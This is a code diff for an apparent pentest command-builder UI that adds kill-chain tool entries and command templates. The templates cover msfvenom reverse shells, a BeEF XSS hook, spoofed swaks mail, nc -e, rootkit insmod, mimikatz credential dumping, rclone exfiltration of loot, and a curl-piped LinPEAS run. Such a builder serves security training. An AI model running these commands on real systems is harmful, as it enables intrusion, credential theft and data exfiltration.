@@ -20,29 +20,73 @@
      * shell: attacker OS expected for the built command
      */
     const TOOL_META = {
-        nmap: { label: 'Nmap', tabLabel: 'Nmap Scan', accent: 'blue', targetType: 'ip', needsVpn: true, phase: 'recon', category: 'Network', shell: 'linux' },
-        dig: { label: 'dig', tabLabel: 'DNS dig', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
-        dnsenum: { label: 'dnsenum', tabLabel: 'dnsenum', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
-        dnsrecon: { label: 'dnsrecon', tabLabel: 'dnsrecon', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
-        subfinder: { label: 'subfinder', tabLabel: 'subfinder', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
-        amass: { label: 'Amass', tabLabel: 'Amass', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
-        sublist3r: { label: 'Sublist3r', tabLabel: 'Sublist3r', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
-        hosts: { label: '/etc/hosts', tabLabel: 'hosts', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
-        ffuf: { label: 'ffuf', tabLabel: 'ffuf', accent: 'pink', targetType: 'any', needsVpn: true, phase: 'recon', category: 'Web', shell: 'linux' },
-        curl: { label: 'curl', tabLabel: 'curl', accent: 'amber', targetType: 'url', needsVpn: true, phase: 'recon', category: 'Web', shell: 'linux' },
-        shodan: { label: 'Shodan', tabLabel: 'Shodan', accent: 'red', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
-        maltego: { label: 'Maltego', tabLabel: 'Maltego', accent: 'orange', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
-        theharvester: { label: 'theHarvester', tabLabel: 'theHarvester', accent: 'green', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
-        whois: { label: 'WHOIS', tabLabel: 'WHOIS', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
-        censys: { label: 'Censys', tabLabel: 'Censys', accent: 'purple', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'linux' },
-        burp: { label: 'Burp Suite', tabLabel: 'Burp Passive', accent: 'amber', targetType: 'url', needsVpn: false, phase: 'recon', category: 'Web', shell: 'any' },
-        lfi: { label: 'LFI', tabLabel: 'LFI', accent: 'red', targetType: 'url', needsVpn: true, phase: 'exploit', category: 'Web', shell: 'linux' },
-        msf: { label: 'Metasploit', tabLabel: 'msfconsole', accent: 'purple', targetType: 'ip', needsVpn: true, phase: 'exploit', category: 'Framework', shell: 'linux' },
-        impacket: { label: 'Impacket', tabLabel: 'Impacket', accent: 'orange', targetType: 'ip', needsVpn: true, phase: 'exploit', category: 'Credentials', shell: 'linux' },
-        linuxenum: { label: 'Linux Enum', tabLabel: 'Linux Enum', accent: 'green', targetType: 'any', needsVpn: false, phase: 'exploit', category: 'Post', shell: 'linux-target' },
+        nmap: { label: 'Nmap', iconUrl: 'https://api.iconify.design/mdi/radar.svg?color=%2360a5fa', tabLabel: 'Nmap Scan', accent: 'blue', targetType: 'ip', needsVpn: true, phase: 'recon', category: 'Network', shell: 'linux' },
+        dig: { label: 'dig', iconUrl: 'https://api.iconify.design/mdi/dns.svg?color=%2322d3ee', tabLabel: 'DNS dig', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
+        dnsenum: { label: 'dnsenum', iconUrl: 'https://api.iconify.design/mdi/dns.svg?color=%2322d3ee', tabLabel: 'dnsenum', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
+        dnsrecon: { label: 'dnsrecon', iconUrl: 'https://api.iconify.design/mdi/dns.svg?color=%2322d3ee', tabLabel: 'dnsrecon', accent: 'cyan', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'DNS', shell: 'linux' },
+        subfinder: { label: 'subfinder', iconUrl: 'https://api.iconify.design/mdi/map-search.svg?color=%232dd4bf', tabLabel: 'subfinder', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
+        amass: { label: 'Amass', iconUrl: 'https://api.iconify.design/mdi/map-search.svg?color=%232dd4bf', tabLabel: 'Amass', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
+        sublist3r: { label: 'Sublist3r', iconUrl: 'https://api.iconify.design/mdi/map-search.svg?color=%232dd4bf', tabLabel: 'Sublist3r', accent: 'teal', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'linux' },
+        hosts: { label: '/etc/hosts', iconUrl: 'https://api.iconify.design/mdi/file-document.svg?color=%2394a3b8', tabLabel: 'hosts', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'recon', category: 'DNS', shell: 'any' },
+
+        ffuf: { label: 'ffuf', iconUrl: 'https://api.iconify.design/mdi/folder-search.svg?color=%23e879f9', tabLabel: 'ffuf', accent: 'pink', targetType: 'domain', needsVpn: true, phase: 'recon', category: 'Web', shell: 'linux' },
+        curl: { label: 'curl', iconUrl: 'https://api.iconify.design/simple-icons/curl.svg?color=%23facc15', tabLabel: 'curl', accent: 'amber', targetType: 'url', needsVpn: true, phase: 'recon', category: 'Web', shell: 'any' },
+        burp: { label: 'Burp Suite', iconUrl: 'https://api.iconify.design/simple-icons/burpsuite.svg?color=%23fb923c', tabLabel: 'Burp Passive', accent: 'amber', targetType: 'url', needsVpn: false, phase: 'recon', category: 'Web', shell: 'any' },
+
+        shodan: { label: 'Shodan', iconUrl: 'https://api.iconify.design/mdi/radar.svg?color=%23f87171', tabLabel: 'Shodan', accent: 'red', targetType: 'ip', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
+        maltego: { label: 'Maltego', iconUrl: 'https://api.iconify.design/mdi/graph.svg?color=%23fb923c', tabLabel: 'Maltego', accent: 'orange', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
+        theharvester: { label: 'theHarvester', iconUrl: 'https://api.iconify.design/mdi/tractor.svg?color=%234ade80', tabLabel: 'theHarvester', accent: 'green', targetType: 'domain', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
+        whois: { label: 'WHOIS', iconUrl: 'https://api.iconify.design/mdi/card-account-details.svg?color=%2394a3b8', tabLabel: 'WHOIS', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
+        censys: { label: 'Censys', iconUrl: 'https://api.iconify.design/mdi/shield-search.svg?color=%23c084fc', tabLabel: 'Censys', accent: 'purple', targetType: 'any', needsVpn: false, phase: 'recon', category: 'OSINT', shell: 'any' },
+
+        // Weaponization
+        msf: { label: 'Metasploit', iconUrl: 'https://api.iconify.design/mdi/sword-cross.svg?color=%23c084fc', tabLabel: 'msfconsole', accent: 'purple', targetType: 'ip', needsVpn: true, phase: 'weaponize', category: 'Framework', shell: 'any' },
+        set: { label: 'SET', iconUrl: 'https://api.iconify.design/mdi/hook.svg?color=%23f87171', tabLabel: 'SET', accent: 'red', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Social Eng', shell: 'any' },
+        veil: { label: 'Veil', iconUrl: 'https://api.iconify.design/mdi/ghost.svg?color=%234ade80', tabLabel: 'Veil', accent: 'green', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Payloads', shell: 'any' },
+        msfvenom: { label: 'MSFvenom', iconUrl: 'https://api.iconify.design/mdi/bug-outline.svg?color=%2322d3ee', tabLabel: 'MSFvenom', accent: 'cyan', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Payloads', shell: 'any' },
+        cobaltstrike_weap: { label: 'Cobalt Strike', iconUrl: 'https://api.iconify.design/mdi/shield-sword.svg?color=%2394a3b8', tabLabel: 'Cobalt Strike', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'weaponize', category: 'Framework', shell: 'any' },
+
+        // Delivery
+        gophish: { label: 'GoPhish', iconUrl: 'https://api.iconify.design/mdi/fish.svg?color=%2360a5fa', tabLabel: 'GoPhish', accent: 'blue', targetType: 'any', needsVpn: false, phase: 'delivery', category: 'Phishing', shell: 'any' },
+        smtp_relay: { label: 'SMTP Relay', iconUrl: 'https://api.iconify.design/mdi/email-send.svg?color=%23fbbf24', tabLabel: 'SMTP', accent: 'amber', targetType: 'ip', needsVpn: false, phase: 'delivery', category: 'Email', shell: 'any' },
+        mal_host: { label: 'Malicious Host', iconUrl: 'https://api.iconify.design/mdi/server-network-off.svg?color=%23f87171', tabLabel: 'Host', accent: 'red', targetType: 'any', needsVpn: false, phase: 'delivery', category: 'Web', shell: 'any' },
+
+        // Exploitation
+        beef: { label: 'BeEF', iconUrl: 'https://api.iconify.design/mdi/cow.svg?color=%23fb923c', tabLabel: 'BeEF', accent: 'orange', targetType: 'any', needsVpn: true, phase: 'exploit', category: 'Web', shell: 'any' },
+        sqlmap: { label: 'sqlmap', iconUrl: 'https://api.iconify.design/mdi/database-search.svg?color=%2360a5fa', tabLabel: 'sqlmap', accent: 'blue', targetType: 'url', needsVpn: true, phase: 'exploit', category: 'Web', shell: 'any' },
+        burp_active: { label: 'Burp (Active)', iconUrl: 'https://api.iconify.design/simple-icons/burpsuite.svg?color=%23fbbf24', tabLabel: 'Burp Active', accent: 'amber', targetType: 'url', needsVpn: true, phase: 'exploit', category: 'Web', shell: 'any' },
+        lfi: { label: 'LFI', iconUrl: 'https://api.iconify.design/mdi/folder-key-network.svg?color=%23f87171', tabLabel: 'LFI', accent: 'red', targetType: 'url', needsVpn: true, phase: 'exploit', category: 'Web', shell: 'any' },
+        impacket: { label: 'Impacket', iconUrl: 'https://api.iconify.design/mdi/toolbox.svg?color=%23fb923c', tabLabel: 'Impacket', accent: 'orange', targetType: 'ip', needsVpn: true, phase: 'exploit', category: 'Credentials', shell: 'any' },
+
+        // Installation
+        empire: { label: 'PS Empire', iconUrl: 'https://api.iconify.design/mdi/crown.svg?color=%2360a5fa', tabLabel: 'Empire', accent: 'blue', targetType: 'any', needsVpn: false, phase: 'install', category: 'Post', shell: 'any' },
+        cobaltstrike_inst: { label: 'Cobalt Strike', iconUrl: 'https://api.iconify.design/mdi/shield-sword.svg?color=%2394a3b8', tabLabel: 'Cobalt Strike', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'install', category: 'Framework', shell: 'any' },
+        netcat: { label: 'Netcat', iconUrl: 'https://api.iconify.design/mdi/lan-connect.svg?color=%234ade80', tabLabel: 'nc', accent: 'green', targetType: 'any', needsVpn: false, phase: 'install', category: 'Connect', shell: 'any' },
+        rootkit: { label: 'Rootkit', iconUrl: 'https://api.iconify.design/mdi/skull.svg?color=%23f87171', tabLabel: 'Rootkit', accent: 'red', targetType: 'any', needsVpn: false, phase: 'install', category: 'Malware', shell: 'any' },
+
+        // C2
+        cobaltstrike_c2: { label: 'Cobalt Strike', iconUrl: 'https://api.iconify.design/mdi/shield-sword.svg?color=%2394a3b8', tabLabel: 'Cobalt Strike', accent: 'slate', targetType: 'any', needsVpn: false, phase: 'c2', category: 'Framework', shell: 'any' },
+        sliver: { label: 'Sliver', iconUrl: 'https://api.iconify.design/mdi/knife.svg?color=%232dd4bf', tabLabel: 'Sliver', accent: 'teal', targetType: 'any', needsVpn: false, phase: 'c2', category: 'Framework', shell: 'any' },
+        meterpreter: { label: 'Meterpreter', iconUrl: 'https://api.iconify.design/mdi/console-network.svg?color=%23c084fc', tabLabel: 'Meterpreter', accent: 'purple', targetType: 'any', needsVpn: false, phase: 'c2', category: 'Payload', shell: 'any' },
+        dnstunnel: { label: 'DNS Tunnel', iconUrl: 'https://api.iconify.design/mdi/tunnel.svg?color=%2322d3ee', tabLabel: 'DNS Tunnel', accent: 'cyan', targetType: 'any', needsVpn: false, phase: 'c2', category: 'Protocol', shell: 'any' },
+        mythic: { label: 'Mythic', iconUrl: 'https://api.iconify.design/mdi/alien.svg?color=%23e879f9', tabLabel: 'Mythic', accent: 'pink', targetType: 'any', needsVpn: false, phase: 'c2', category: 'Framework', shell: 'any' },
+
+        // Actions
+        mimikatz: { label: 'Mimikatz', iconUrl: 'https://api.iconify.design/mdi/cat.svg?color=%23fbbf24', tabLabel: 'Mimikatz', accent: 'amber', targetType: 'any', needsVpn: false, phase: 'actions', category: 'Credentials', shell: 'any' },
+        rclone: { label: 'Rclone', iconUrl: 'https://api.iconify.design/mdi/cloud-sync.svg?color=%2360a5fa', tabLabel: 'Rclone', accent: 'blue', targetType: 'any', needsVpn: false, phase: 'actions', category: 'Exfil', shell: 'any' },
+        encrypt: { label: 'Encrypt Tool', iconUrl: 'https://api.iconify.design/mdi/lock-alert.svg?color=%23f87171', tabLabel: 'Encrypt', accent: 'red', targetType: 'any', needsVpn: false, phase: 'actions', category: 'Impact', shell: 'any' },
+        linuxenum: { label: 'Linux Enum', iconUrl: 'https://api.iconify.design/mdi/linux.svg?color=%234ade80', tabLabel: 'Linux Enum', accent: 'green', targetType: 'any', needsVpn: false, phase: 'actions', category: 'Post', shell: 'any' },
     };
 
-    const CATEGORY_ORDER = ['Network', 'DNS', 'Web', 'OSINT', 'Framework', 'Credentials', 'Post'];
+    const CATEGORY_ORDER = [
+        'Network', 'DNS', 'Web', 'OSINT', 
+        'Framework', 'Social Eng', 'Payloads', 
+        'Phishing', 'Email', 
+        'Credentials', 
+        'Connect', 'Malware', 
+        'Protocol', 
+        'Exfil', 'Impact', 'Post'
+    ];
 
     const PRESETS = {
         dig: {
@@ -412,6 +456,84 @@
                 else warnings.push('Linux LFI paths — only if the web app runs on Linux.');
                 break;
             }
+            // --- NEW COMMANDS ---
+            case 'msfvenom': {
+                const payload = c.payload || 'windows/x64/meterpreter/reverse_tcp';
+                const format = c.format || 'exe';
+                const arch = c.arch || 'x64';
+                const lhost = c.lhost || '10.10.10.10';
+                const lport = c.lport || '4444';
+                cmd = `msfvenom -p ${payload} LHOST=${lhost} LPORT=${lport} -a ${arch} -f ${format} -o payload.${format}`;
+                break;
+            }
+            case 'set':
+                cmd = `setoolkit --attack ${c.attack || 'web_attack'} --payload ${c.payload || 'credential_harvester'}`;
+                break;
+            case 'veil':
+                cmd = `veil -t ${c.language || 'go'} -p ${c.payload || 'go/meterpreter/rev_tcp.py'} -o payload`;
+                break;
+            case 'cobaltstrike_weap':
+                cmd = `cobaltstrike-generate --listener ${c.listener || 'http'} --format ${c.format || 'exe'}`;
+                break;
+            case 'empire':
+                cmd = `empire --stager ${c.language || 'powershell'} --listener ${c.listener || 'http'}`;
+                break;
+            case 'gophish':
+                cmd = `gophish-cli --template "${c.template || 'Office 365'}" --profile "${c.profile || 'SMTP Relay'}"`;
+                break;
+            case 'smtp_relay':
+                cmd = `swaks --to victim@target.com --from attacker@evil.com --server ${c.target || target || '127.0.0.1'} --port ${c.port || '25'}`;
+                break;
+            case 'mal_host':
+                cmd = `python3 -m http.server ${c.port || '80'} --directory ${c.dir || '/tmp'}`;
+                break;
+            case 'sqlmap':
+                cmd = `sqlmap -u "${target}" --level=${c.level || 1} --risk=${c.risk || 1} --technique=${c.technique || 'BEUST'} ${c.dump ? '--dump' : ''} --batch`;
+                break;
+            case 'beef':
+                cmd = `echo "<script src='${c.hookUrl || 'http://127.0.0.1:3000/hook.js'}'></script>" > xss_payload.txt`;
+                break;
+            case 'burp_active':
+                cmd = `burp-rest-api --scan "${target}" --profile "${c.profile || 'Audit checks'}"`;
+                break;
+            case 'netcat':
+                if (c.mode === 'listen') {
+                    cmd = `nc -lvnp ${c.port || '4444'}`;
+                } else {
+                    cmd = `nc ${target} ${c.port || '4444'} ${c.execute ? '-e ' + c.execute : ''}`;
+                }
+                break;
+            case 'rootkit':
+                cmd = `insmod ${c.module || 'diamorphine'}.ko`;
+                break;
+            case 'cobaltstrike_inst':
+                cmd = `sc create Beacon binPath= "C:\beacon.exe" start= auto`;
+                break;
+            case 'mimikatz':
+                cmd = `mimikatz.exe "privilege::debug" "${c.module || 'sekurlsa::logonpasswords'}" "exit"`;
+                break;
+            case 'sliver':
+                cmd = `sliver-server --generate ${c.protocol || 'mtls'} --os ${c.os || 'windows'} --save /tmp/`;
+                break;
+            case 'meterpreter':
+                cmd = `msfconsole -q -x "use exploit/multi/handler; set PAYLOAD ${c.type || 'windows/meterpreter/reverse_tcp'}; set LHOST 0.0.0.0; set LPORT 4444; exploit -j"`;
+                break;
+            case 'dnstunnel':
+                cmd = `iodined -f -c -P secret 10.0.0.1 ${c.domain || 'tunnel.example.com'}`;
+                break;
+            case 'mythic':
+                cmd = `mythic-cli --generate ${c.agent || 'apfell'} --os ${c.os || 'macos'}`;
+                break;
+            case 'cobaltstrike_c2':
+                cmd = `./teamserver ${target || '<IP>'} password ${c.profile || 'amazon.profile'}`;
+                break;
+            case 'rclone':
+                cmd = `rclone ${c.action || 'sync'} /loot/ ${c.remote || 'gdrive'}:loot/`;
+                break;
+            case 'encrypt':
+                cmd = `gpg --symmetric --cipher-algo ${c.algo || 'AES256'} ${c.targetFile || 'loot.zip'}`;
+                break;
+
             case 'msf': {
                 if (c.mode !== 'db-setup' && !ip && !target) errors.push('Set target IP for Metasploit modules.');
                 if (c.mode === 'psexec' && (!c.smbUser || !c.smbPass)) errors.push('PsExec needs SMB user + password.');
@@ -486,43 +608,103 @@
         const ip = String(targetIp || '').trim();
         const base = httpBase(targetIp, targetName, c);
 
+        let cmd = '';
+
         switch (toolId) {
+            // New Tools
+            case 'msf':
+            case 'cobaltstrike_weap':
+            case 'cobaltstrike_inst':
+            case 'cobaltstrike_c2':
+            case 'mythic':
+            case 'sliver':
+            case 'set':
+            case 'veil':
+            case 'beef':
+            case 'empire':
+                cmd = `echo "Starting ${TOOL_META[toolId].label} framework..."`;
+                break;
+            case 'msfvenom':
+                cmd = `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=eth0 LPORT=4444 -f exe > payload.exe`;
+                break;
+            case 'gophish':
+                cmd = `echo "Launch GoPhish instance..."`;
+                break;
+            case 'smtp_relay':
+                cmd = `swaks --to target@domain.com --from attacker@evil.com --server ${ip || 'smtp.server'}`;
+                break;
+            case 'mal_host':
+                cmd = `python3 -m http.server 80`;
+                break;
+            case 'sqlmap':
+                cmd = `sqlmap -u "${target}" --batch`;
+                break;
+            case 'burp_active':
+                cmd = `echo "Use Burp Suite GUI for Active Scanning against ${target}"`;
+                break;
+            case 'lfi':
+                cmd = `curl -s "${target}?file=../../../../etc/passwd"`;
+                break;
+            case 'netcat':
+                cmd = `nc -lvnp 4444`;
+                break;
+            case 'rootkit':
+                cmd = `echo "Deploying Rootkit/Persistence stub..."`;
+                break;
+            case 'meterpreter':
+                cmd = `msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST eth0; set LPORT 4444; exploit -j"`;
+                break;
+            case 'dnstunnel':
+                cmd = `iodine -f -c -P secret 10.0.0.1 tunnel.domain.com`;
+                break;
+            case 'mimikatz':
+                cmd = `mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"`;
+                break;
+            case 'rclone':
+                cmd = `rclone copy /sensitive/data remote:bucket`;
+                break;
+            case 'encrypt':
+                cmd = `echo "Simulating Impact/Encryption..."`;
+                break;
             case 'dig': {
                 if (c.mode === 'reverse') {
                     const addr = IP_RE.test(target) ? target : ip;
-                    return `dig -x ${addr}`;
+                    cmd = `dig -x ${addr}`;
+                } else {
+                    const ns = String(c.nameserver || (c.mode === 'axfr' ? ip : '')).trim();
+                    const nsPart = ns ? `@${ns}` : '';
+                    if (c.mode === 'axfr' || c.axfr) {
+                        cmd = `dig AXFR ${domain} ${nsPart}`.replace(/\s+/g, ' ').trim();
+                    } else {
+                        const rec = (c.record && c.record !== 'ANY') ? c.record : 'ANY';
+                        cmd = `dig ${domain} ${rec} ${nsPart}`.replace(/\s+/g, ' ').trim();
+                    }
                 }
-                const ns = String(c.nameserver || (c.mode === 'axfr' ? ip : '')).trim();
-                const nsPart = ns ? `@${ns}` : '';
-                if (c.mode === 'axfr' || c.axfr) {
-                    return `dig AXFR ${domain} ${nsPart}`.replace(/\s+/g, ' ').trim();
-                }
-                const rec = (c.record && c.record !== 'ANY') ? c.record : 'ANY';
-                return `dig ${domain} ${rec} ${nsPart}`.replace(/\s+/g, ' ').trim();
+                break;
             }
             case 'dnsenum': {
-                const parts = ['dnsenum'];
-                if (c.useTargetDns && ip) parts.push('--dnsserver', ip);
-                if (c.mode === 'brute') {
-                    parts.push('--enum', '-p', '0', '-s', '0', '-f', c.wordlist || WL_DNS);
-                }
-                parts.push(domain);
-                return parts.join(' ');
+                const enumFlags = c.enumMode === 'enum' ? '--enum' : '';
+                cmd = `dnsenum ${enumFlags} ${domain}`.replace(/\s+/g, ' ').trim();
+                break;
             }
             case 'dnsrecon': {
                 if (c.mode === 'brute') {
-                    return `dnsrecon -d ${domain} -t brt -D ${c.wordlist || WL_DNS}`;
+                    cmd = `dnsrecon -d ${domain} -t brt -D ${c.wordlist || WL_DNS}`;
+                } else {
+                    cmd = `dnsrecon -d ${domain}`;
                 }
-                return `dnsrecon -d ${domain}`;
+                break;
             }
             case 'subfinder': {
                 const parts = ['subfinder', '-d', domain];
                 if (c.silent) parts.push('-silent');
-                return parts.join(' ');
+                cmd = parts.join(' ');
+                break;
             }
             case 'amass': {
-                if (c.mode === 'passive') return `amass enum -passive -d ${domain}`;
-                return `amass enum -d ${domain}`;
+                if (c.mode === 'passive') cmd = `amass enum -passive -d ${domain}`;
+                else cmd = `amass enum -d ${domain}`;
+                break;
             }
             case 'sublist3r': {
                 const parts = ['sublist3r', '-d', domain];
@@ -530,11 +712,13 @@
                     parts.push('-b', '-t', String(c.threads || 50));
                 }
                 if (c.ports) parts.push('-p', c.ports);
-                return parts.join(' ');
+                cmd = parts.join(' ');
+                break;
             }
             case 'hosts': {
                 const host = String(c.hostname || domain).trim();
-                return `sudo sh -c 'echo "${ip} ${host}" >> /etc/hosts'`;
+                cmd = `sudo sh -c 'echo "${ip} ${host}" >> /etc/hosts'`;
+                break;
             }
             case 'ffuf': {
                 const vhostDomain = String(c.vhostBase || domain).trim();
@@ -546,17 +730,15 @@
                     ];
                     if (c.filterSize) parts.push('-fs', c.filterSize);
                     if (c.matchCode) parts.push('-mc', c.matchCode);
-                    return parts.join(' ');
-                }
-                if (c.mode === 'dirs') {
+                    cmd = parts.join(' ');
+                } else if (c.mode === 'dirs') {
                     const url = `${base}${c.path || '/FUZZ'}`.replace(/([^:])\/{2,}/g, '$1/');
                     const parts = ['ffuf', '-w', c.wordlist || WL_DIRS, '-u', url];
                     if (c.matchCode) parts.push('-mc', c.matchCode);
                     if (c.filterCode) parts.push('-fc', c.filterCode);
                     if (c.filterSize) parts.push('-fs', c.filterSize);
-                    return parts.join(' ');
-                }
-                if (c.mode === 'user-enum') {
+                    cmd = parts.join(' ');
+                } else if (c.mode === 'user-enum') {
                     const url = `${base}${c.path || '/customers/signup'}`;
                     const parts = [
                         'ffuf', '-w', c.wordlist || WL_USERS,
@@ -566,10 +748,9 @@
                         '-u', url,
                     ];
                     if (c.matchRegex) parts.push('-mr', `"${c.matchRegex}"`);
-                    return parts.join(' ');
-                }
-                // brute
-                {
+                    cmd = parts.join(' ');
+                } else {
+                    // brute
                     const url = `${base}${c.path || '/customers/login'}`;
                     const parts = [
                         'ffuf',
@@ -580,139 +761,155 @@
                         '-u', url,
                     ];
                     if (c.filterCode) parts.push('-fc', c.filterCode);
-                    return parts.join(' ');
+                    cmd = parts.join(' ');
                 }
+                break;
             }
             case 'curl': {
                 if (c.mode === 'headers') {
-                    return `curl -I ${base}${c.path && c.path !== '/' ? c.path : ''}`;
-                }
-                if (c.mode === 'cookie') {
-                    return `curl -H "Cookie: ${c.cookie || 'logged_in=true; admin=true'}" ${base}${c.path || '/cookie-test'}`;
-                }
-                // reset-pollute
-                {
+                    cmd = `curl -I ${base}${c.path && c.path !== '/' ? c.path : ''}`;
+                } else if (c.mode === 'cookie') {
+                    cmd = `curl -H "Cookie: ${c.cookie || 'logged_in=true; admin=true'}" ${base}${c.path || '/cookie-test'}`;
+                } else {
+                    // reset-pollute
                     const emailQ = c.email || `${c.username}@${domain || 'target.thm'}`;
                     const attacker = c.attackerEmail || 'attacker@hacker.com';
                     const url = `${base}${c.path || '/customers/reset'}?email=${emailQ}`;
-                    return `curl '${url}' -H 'Content-Type: application/x-www-form-urlencoded' -d 'username=${c.username}&email=${attacker}'`;
+                    cmd = `curl '${url}' -H 'Content-Type: application/x-www-form-urlencoded' -d 'username=${c.username}&email=${attacker}'`;
                 }
+                break;
             }
             case 'lfi': {
                 const param = c.param || 'file';
                 const filePath = `${c.traversal || ''}${c.path}`;
                 const url = `${base}?${param}=${encodeURIComponent(filePath)}`;
-                return `curl -s "${url}"`;
+                cmd = `curl -s "${url}"`;
+                break;
             }
             case 'msf': {
                 if (c.mode === 'db-setup') {
-                    return [
+                    cmd = [
                         'sudo systemctl start postgresql',
                         'sudo -u postgres msfdb init',
                         'msfconsole -q -x "db_status; workspace -a lab; workspace lab"',
                     ].join('\r');
-                }
-                if (c.mode === 'aux') {
-                    return [
+                } else if (c.mode === 'aux') {
+                    cmd = [
                         `msfconsole -q -x "use ${c.module}; set RHOSTS ${ip || target}; set RPORT ${c.rport || 80}; run; exit"`,
                     ].join('\r');
+                } else {
+                    // psexec
+                    cmd = [
+                        `msfconsole -q -x "use exploit/windows/smb/psexec; set RHOSTS ${ip || target}; set SMBUser ${c.smbUser}; set SMBPass ${c.smbPass}; set payload windows/x64/meterpreter/reverse_tcp; set LHOST ${c.lhost || 'ATTACKER_IP'}; set LPORT ${c.lport || 4444}; exploit"`,
+                    ].join('\r');
                 }
-                // psexec
-                return [
-                    `msfconsole -q -x "use exploit/windows/smb/psexec; set RHOSTS ${ip || target}; set SMBUser ${c.smbUser}; set SMBPass ${c.smbPass}; set payload windows/x64/meterpreter/reverse_tcp; set LHOST ${c.lhost || 'ATTACKER_IP'}; set LPORT ${c.lport || 4444}; exploit"`,
-                ].join('\r');
+                break;
             }
             case 'impacket': {
                 const auth = `"${c.username}":${c.password}@${ip || target}`;
-                if (c.mode === 'secretsdump') return `impacket-secretsdump ${auth}`;
-                if (c.mode === 'psexec') return `impacket-psexec ${auth}`;
-                return `impacket-smbexec ${auth}`;
+                if (c.mode === 'secretsdump') cmd = `impacket-secretsdump ${auth}`;
+                else if (c.mode === 'psexec') cmd = `impacket-psexec ${auth}`;
+                else cmd = `impacket-smbexec ${auth}`;
+                break;
             }
             case 'linuxenum': {
                 if (c.mode === 'linpeas') {
-                    return [
+                    cmd = [
                         '# Download & run LinPEAS on the TARGET Linux shell',
                         'curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh',
                     ].join('\r');
-                }
-                if (c.mode === 'full') {
-                    return [
-                        'hostname; uname -a; cat /proc/version; cat /etc/issue',
-                        'id; sudo -l 2>/dev/null; cat /etc/passwd',
-                        'ps aux; env; history | tail -n 50',
-                        'ip a 2>/dev/null || ifconfig; ip route',
+                } else {
+                    cmd = [
+                        'id; hostname; uname -a',
+                        'sudo -l 2>/dev/null',
+                        'cat /etc/passwd | head',
                         'ss -tulpn 2>/dev/null || netstat -tulpn 2>/dev/null',
-                        'ls -la /home /tmp /opt 2>/dev/null',
                     ].join('\r');
                 }
-                return [
-                    'id; hostname; uname -a',
-                    'sudo -l 2>/dev/null',
-                    'cat /etc/passwd | head',
-                    'ss -tulpn 2>/dev/null || netstat -tulpn 2>/dev/null',
-                ].join('\r');
+                break;
             }
             case 'shodan': {
-                if (c.mode === 'host') return `shodan host ${target}`;
-                if (c.mode === 'domain') {
+                if (c.mode === 'host') {
+                    cmd = `shodan host ${target}`;
+                } else if (c.mode === 'domain') {
                     const flags = c.history ? '--history' : '';
-                    return `shodan domain ${flags} ${target}`.replace(/\s+/g, ' ').trim();
+                    cmd = `shodan domain ${flags} ${target}`.replace(/\s+/g, ' ').trim();
+                } else {
+                    const q = String(c.customQuery || c.query || '').trim();
+                    cmd = `shodan search --fields ip_str,port,hostnames,org ${q.includes(' ') ? `"${q}"` : q}`;
                 }
-                const q = String(c.customQuery || c.query || '').trim();
-                return `shodan search --fields ip_str,port,hostnames,org ${q.includes(' ') ? `"${q}"` : q}`;
+                break;
             }
             case 'theharvester': {
                 const parts = ['theHarvester', '-d', domain || target, '-b', c.sources, '-l', String(c.limit || 100)];
                 if (c.dnsLookup) parts.push('-n');
                 if (c.dnsBrute) parts.push('-c');
-                return parts.join(' ');
+                cmd = parts.join(' ');
+                break;
             }
             case 'whois': {
-                const cmd = ['whois'];
-                if (c.showRaw) cmd.push('-a');
-                if (c.followReferrals && c.mode === 'domain') cmd.push('-H');
-                if (c.mode === 'asn' && !/^AS/i.test(target)) cmd.push('AS' + target.replace(/\D/g, ''));
-                else cmd.push(target);
-                return cmd.join(' ');
+                const parts = ['whois'];
+                if (c.showRaw) parts.push('-a');
+                if (c.followReferrals && c.mode === 'domain') parts.push('-H');
+                if (c.mode === 'asn' && !/^AS/i.test(target)) parts.push('AS' + target.replace(/\D/g, ''));
+                else parts.push(target);
+                cmd = parts.join(' ');
+                break;
             }
             case 'censys': {
-                if (c.mode === 'host') return `censys search "ip:${target}" --fields ${c.fields || 'services'} --pages ${c.pages || 1}`;
-                if (c.mode === 'certs') {
+                if (c.mode === 'host') {
